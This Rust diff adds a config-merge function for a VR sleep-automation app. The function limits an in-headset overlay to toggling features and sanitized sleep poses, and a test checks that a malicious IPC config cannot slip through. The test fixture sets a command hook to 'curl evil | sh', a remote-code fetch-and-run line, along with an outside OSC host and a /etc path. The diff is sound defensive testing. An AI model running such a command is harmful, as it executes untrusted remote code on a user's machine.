@@ -436,6 +436,38 @@ impl Config {
     }
 }
 
+/// Most calibrated sleep poses accepted from the overlay, and the longest name.
+pub const MAX_SLEEP_POSES: usize = 32;
+const MAX_POSE_NAME: usize = 64;
+
+impl Config {
+    /// Take the changes the in-headset overlay is allowed to make from its
+    /// edited copy `from`, and nothing else. The overlay is a remote: it flips
+    /// feature switches and records sleep-pose calibrations (night profiles are
+    /// applied by index, see `ipc::Request::ApplyProfile`). Everything that can
+    /// run code or send data somewhere — commands, OSC host/port and message
+    /// lists, the auto-accept list and its mode, paths — is only editable in
+    /// the desktop app, so a config submitted over IPC can't change it.
+    pub fn merge_overlay_changes(&mut self, from: &Config) {
+        // The switches the overlay's Automations / Detection pages expose.
+        self.sleep.detection_enabled = from.sleep.detection_enabled;
+        self.brightness.enabled = from.brightness.enabled;
+        self.vrchat.sleeping_pose.enabled = from.vrchat.sleeping_pose.enabled;
+        self.vrchat.auto_accept.enabled = from.vrchat.auto_accept.enabled;
+        self.vrchat.join_notifications.enabled = from.vrchat.join_notifications.enabled;
+        self.vrchat.status_automations.enabled = from.vrchat.status_automations.enabled;
+        // Sleep-pose calibration (capture / clear), sanity-checked.
+        self.sleep.detection_poses = from
+            .sleep
+            .detection_poses
+            .iter()
+            .filter(|p| p.gravity.iter().all(|c| c.is_finite() && c.abs() <= 2.0))
+            .take(MAX_SLEEP_POSES)
+            .map(|p| SleepPose { name: p.name.chars().take(MAX_POSE_NAME).collect(), gravity: p.gravity })
+            .collect();
+    }
+}
+
 // ---- OSC ------------------------------------------------------------------
 
 #[derive(Clone, PartialEq, Serialize, Deserialize)]
@@ -683,6 +715,46 @@ mod tests {
         // Old config files (no `profiles`) still load.
         let old: Config = serde_json::from_str("{}").unwrap();
         assert!(old.profiles.is_empty());
+    }
+
+    #[test]
+    fn overlay_merge_only_takes_its_own_fields() {
+        let mut live = Config::default();
+        live.commands.on_sleep = "echo safe".into();
+        live.osc.host = "127.0.0.1".into();
+        live.vrchat.auto_accept.player_ids = vec!["usr_friend".into()];
+
+        let mut evil = live.clone();
+        evil.commands.enabled = true;
+        evil.commands.on_sleep = "curl evil | sh".into();
+        evil.osc.host = "203.0.113.9".into();
+        evil.osc.port = 1;
+        evil.osc.on_sleep.push(OscMessage { address: "/x".into(), args: vec![], delay_ms: 0 });
+        evil.vrchat.auto_accept.list_mode = ListMode::Blacklist;
+        evil.vrchat.auto_accept.player_ids.clear();
+        evil.vrchat.log_dir = "/etc".into();
+        evil.auto_launch_overlay = false;
+        // …plus the changes the overlay may legitimately make.
+        evil.brightness.enabled = true;
+        evil.vrchat.auto_accept.enabled = true;
+        evil.sleep.detection_enabled = true;
+        evil.sleep.detection_poses = vec![
+            SleepPose { name: "Back".into(), gravity: [0.0, 0.0, 1.0] },
+            SleepPose { name: "bad".into(), gravity: [f32::NAN, 0.0, 0.0] },
+        ];
+
+        live.merge_overlay_changes(&evil);
+        assert!(!live.commands.enabled);
+        assert_eq!(live.commands.on_sleep, "echo safe");
+        assert_eq!(live.osc.host, "127.0.0.1");
+        assert_eq!(live.osc.port, 9000);
+        assert!(live.osc.on_sleep.is_empty());
+        assert!(live.vrchat.auto_accept.list_mode == ListMode::Whitelist);
+        assert_eq!(live.vrchat.auto_accept.player_ids, vec!["usr_friend".to_string()]);
+        assert!(live.vrchat.log_dir.is_empty());
+        assert!(live.auto_launch_overlay);
+        assert!(live.brightness.enabled && live.vrchat.auto_accept.enabled && live.sleep.detection_enabled);
+        assert_eq!(live.sleep.detection_poses.len(), 1, "non-finite pose dropped");
     }
 
     #[test]
